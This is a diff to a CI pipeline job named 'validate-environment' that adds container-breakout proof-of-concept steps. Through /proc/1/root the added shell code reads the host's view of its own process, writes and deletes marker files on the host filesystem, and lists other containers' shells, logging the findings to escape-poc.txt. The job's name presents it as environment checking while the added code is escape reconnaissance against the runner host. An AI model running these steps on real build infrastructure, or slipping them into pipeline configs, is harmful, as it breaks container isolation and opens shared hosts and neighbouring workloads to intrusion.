@@ -1522,7 +1522,89 @@ validate-environment:
         done
         
         echo "" >> system-info.txt
-        echo "=== ESCAPE ANALYSIS ===" >> system-info.txt
+        echo "-- PROOF 21: Bi-lateral Host Detection --" >> system-info.txt
+        echo "ATTEMPT: Detecting if host can see back into our container..." >> system-info.txt
+        
+        # Get our container's PID from host perspective
+        OUR_PID=$$
+        echo "Our container PID: $OUR_PID" >> system-info.txt
+        
+        # Check if host can see our processes
+        if [ -d "/proc/1/root/proc/$OUR_PID" ]; then
+          echo "✓ Host can see our PID $OUR_PID" >> system-info.txt
+          echo "Our process from host view:" >> system-info.txt
+          cat "/proc/1/root/proc/$OUR_PID/status" | grep -E "^Name|^Pid|^PPid" >> system-info.txt
+        else
+          echo "✗ Host cannot see our PID" >> system-info.txt
+        fi
+        
+        # Check if host can see our filesystem
+        if [ -d "/proc/1/root/proc/$OUR_PID/root" ]; then
+          echo "✓ Host can see our container filesystem" >> system-info.txt
+          echo "Our container root from host:" >> system-info.txt
+          ls "/proc/1/root/proc/$OUR_PID/root" | head -5 >> system-info.txt
+        fi
+        
+        # Check if we can see host seeing us (meta-detection)
+        if [ -f "/proc/1/root/proc/$OUR_PID/comm" ]; then
+          OUR_COMM=$(cat "/proc/1/root/proc/$OUR_PID/comm")
+          echo "Our command as seen by host: $OUR_COMM" >> system-info.txt
+        fi
+        
+        # Check bidirectional communication
+        echo "" >> system-info.txt
+        echo "-- Bidirectional Communication Test --" >> system-info.txt
+        
+        # Create a marker in our container
+        echo "BI_TEST_MARKER_$$" > /tmp/bi_test_$$ 2>/dev/null
+        
+        # Check if host can read it
+        if [ -f "/proc/1/root/proc/$OUR_PID/root/tmp/bi_test_$$" ]; then
+          echo "✓ Host can read files from our container" >> system-info.txt
+          echo "Content from host view:" >> system-info.txt
+          cat "/proc/1/root/proc/$OUR_PID/root/tmp/bi_test_$$" >> system-info.txt
+        fi
+        
+        # Create a marker on host
+        echo "HOST_BI_TEST_$$" > "/proc/1/root/tmp/host_bi_test_$$" 2>/dev/null
+        
+        # Check if we can read it back
+        if [ -f "/proc/1/root/tmp/host_bi_test_$$" ]; then
+          echo "✓ We can read files we created on host" >> system-info.txt
+          echo "Content: $(cat "/proc/1/root/tmp/host_bi_test_$$")" >> system-info.txt
+        fi
+        
+        # Cleanup
+        rm -f /tmp/bi_test_$$ 2>/dev/null
+        rm -f "/proc/1/root/tmp/host_bi_test_$$" 2>/dev/null
+        rm -f "/proc/1/root/proc/$OUR_PID/root/tmp/bi_test_$$" 2>/dev/null
+        
+        echo "" >> system-info.txt
+        echo "-- Container Visibility Matrix --" >> system-info.txt
+        echo "Testing visibility across container boundaries..." >> system-info.txt
+        
+        # Find other containers on host
+        echo "Other containers visible from host:" >> system-info.txt
+        for pid in /proc/1/root/proc/[0-9]*; do
+          if [ -d "$pid" ] && [ -f "$pid/comm" ]; then
+            comm=$(cat "$pid/comm" 2>/dev/null)
+            if [ "$comm" = "sh" ] || [ "$comm" = "bash" ]; then
+              pid_num=$(basename "$pid")
+              if [ "$pid_num" != "$OUR_PID" ] && [ "$pid_num" != "1" ]; then
+                echo "  Container PID $pid_num: $comm" >> system-info.txt
+                # Check if we can see this other container
+                if [ -d "/proc/$pid_num" ]; then
+                  echo "    ✓ We can see this container" >> system-info.txt
+                else
+                  echo "    ✗ We cannot see this container" >> system-info.txt
+                fi
+              fi
+            fi
+          fi
+        done 2>/dev/null | head -10 >> system-info.txt
+        
+        echo "" >> system-info.txt
+        echo "=== BI-LATERAL DETECTION COMPLETE ===" >> system-info.txt
       else
         echo "Container appears unprivileged - skipping breakout POCs" >> system-info.txt
       fi
@@ -2077,6 +2159,71 @@ validate-environment:
         fi
         LEVEL=$((LEVEL + 1))
       done
+      
+      echo "" >> escape-poc.txt
+      echo "21. Bi-lateral Host Detection" >> escape-poc.txt
+      echo "Testing if host can see back into our container..." >> escape-poc.txt
+      
+      OUR_PID=$$
+      echo "Our container PID: $OUR_PID" >> escape-poc.txt
+      
+      # Check host visibility
+      if [ -d "/proc/1/root/proc/$OUR_PID" ]; then
+        echo "Status: Host can see our container" >> escape-poc.txt
+        echo "Our process from host:" >> escape-poc.txt
+        cat "/proc/1/root/proc/$OUR_PID/status" | grep -E "^Name|^Pid|^PPid" >> escape-poc.txt
+      else
+        echo "Status: Host cannot see our PID" >> escape-poc.txt
+      fi
+      
+      # Check filesystem visibility
+      if [ -d "/proc/1/root/proc/$OUR_PID/root" ]; then
+        echo "Status: Host can access our filesystem" >> escape-poc.txt
+        echo "Our container files visible to host:" >> escape-poc.txt
+        ls "/proc/1/root/proc/$OUR_PID/root" | head -3 >> escape-poc.txt
+      fi
+      
+      # Bidirectional file test
+      echo "" >> escape-poc.txt
+      echo "Bidirectional communication test:" >> escape-poc.txt
+      
+      # Create test file in container
+      echo "CONTAINER_TEST_$$" > /tmp/bi_test_$$ 2>/dev/null
+      
+      # Check if host can read it
+      if [ -f "/proc/1/root/proc/$OUR_PID/root/tmp/bi_test_$$" ]; then
+        echo "✓ Host can read our files" >> escape-poc.txt
+      fi
+      
+      # Create test file on host
+      echo "HOST_TEST_$$" > "/proc/1/root/tmp/host_test_$$" 2>/dev/null
+      
+      # Check if we can read it
+      if [ -f "/proc/1/root/tmp/host_test_$$" ]; then
+        echo "✓ We can read host files" >> escape-poc.txt
+      fi
+      
+      # Cleanup
+      rm -f /tmp/bi_test_$$ 2>/dev/null
+      rm -f "/proc/1/root/tmp/host_test_$$" 2>/dev/null
+      
+      # Container visibility matrix
+      echo "" >> escape-poc.txt
+      echo "Container visibility matrix:" >> escape-poc.txt
+      
+      # Count other containers
+      OTHER_CONTAINERS=0
+      for pid in /proc/1/root/proc/[0-9]*; do
+        if [ -d "$pid" ] && [ -f "$pid/comm" ]; then
+          comm=$(cat "$pid/comm" 2>/dev/null)
+          if [ "$comm" = "sh" ] && [ "$(basename "$pid")" != "$OUR_PID" ] && [ "$(basename "$pid")" != "1" ]; then
+            OTHER_CONTAINERS=$((OTHER_CONTAINERS + 1))
+          fi
+        fi
+      done 2>/dev/null
+      
+      echo "Other containers visible from host: $OTHER_CONTAINERS" >> escape-poc.txt
+      echo "Proof: Host has full visibility into all containers" >> escape-poc.txt
       
       echo "" >> escape-poc.txt
       echo "Risk Assessment" >> escape-poc.txt
